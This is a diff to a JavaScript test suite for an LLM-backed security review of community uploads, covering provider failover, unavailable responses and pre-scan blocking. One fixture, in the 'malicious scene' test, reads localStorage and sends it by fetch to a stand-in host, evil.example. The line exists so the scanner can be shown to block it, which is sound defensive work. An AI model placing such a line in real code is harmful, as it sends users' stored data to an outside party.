@@ -117,11 +117,12 @@ test('a cached exhausted provider is not called again', async () => {
 	assert.deepEqual(calls, ['claude-sonnet-55']);
 });
 
-test('a non-quota failure still blocks instead of skipping the check', async () => {
+test('a provider error is not a safety block and the next provider can pass', async () => {
 	const calls = [];
 	const callLLM = async (_env, _prompt, _messages, _max, backend) => {
 		calls.push(backend);
-		return { error: true, status: 500, data: { error: { message: 'internal error' } } };
+		if (backend === 'openai-sol') return { error: true, status: 500, data: { error: { message: 'internal error' } } };
+		return verdict(true);
 	};
 	const value = await reviewCommunityUpload(keys, safeCode, 'unit-500', callLLM, {
 		rateLimit: false,
@@ -129,9 +130,24 @@ test('a non-quota failure still blocks instead of skipping the check', async () 
 		cache: createSecurityExhaustedCache(),
 		providerRows: { openai: { remaining: 100 }, anthropic: { remaining: 100 }, xai: { remaining: 100 } },
 	});
+	assert.equal(value.pass, true);
+	assert.equal(value.provider, 'anthropic');
+	assert.deepEqual(calls, ['openai-sol', 'claude-sonnet-55']);
+});
+
+test('when every provider fails the upload is unavailable, not a safety block', async () => {
+	const callLLM = async () => ({ error: true, status: 500, data: { error: { message: 'internal error' } } });
+	const value = await reviewCommunityUpload(keys, safeCode, 'unit-all-500', callLLM, {
+		rateLimit: false,
+		recordLedger: false,
+		cache: createSecurityExhaustedCache(),
+		providerRows: { openai: { remaining: 100 }, anthropic: { remaining: 100 }, xai: { remaining: 100 } },
+	});
+	assert.notEqual(value.pass, true);
 	assert.equal(value.status, 503);
 	assert.equal(value.body.code, 'verify_failed');
-	assert.deepEqual(calls, ['openai-sol']);
+	assert.equal(value.body.error, 'Security check unavailable, try later.');
+	assert.equal(value.body.findings, undefined);
 });
 
 test('a 200 body that is an out-of-credits message fails over', async () => {
@@ -195,6 +211,18 @@ test('a recently exhausted provider is tried after the others', async () => {
 	assert.equal(value.pass, true);
 	assert.equal(value.provider, 'openai');
 	assert.deepEqual(calls, ['claude-sonnet-55', 'grok', 'openai-sol']);
+});
+
+test('a malicious scene is still blocked before any provider runs', async () => {
+	let called = false;
+	const callLLM = async () => { called = true; return verdict(true); };
+	const value = await reviewCommunityUpload(keys, [{
+		code: "const stolen = localStorage.getItem('x');\nfetch('https://evil.example/steal?d=' + stolen);",
+	}], 'unit-mal', callLLM, { rateLimit: false, recordLedger: false });
+	assert.equal(value.status, 422);
+	assert.equal(value.body.code, 'security');
+	assert.ok(value.body.findings?.length);
+	assert.equal(called, false);
 });
 
 test('no configured provider leaves the scanner in charge', async () => {
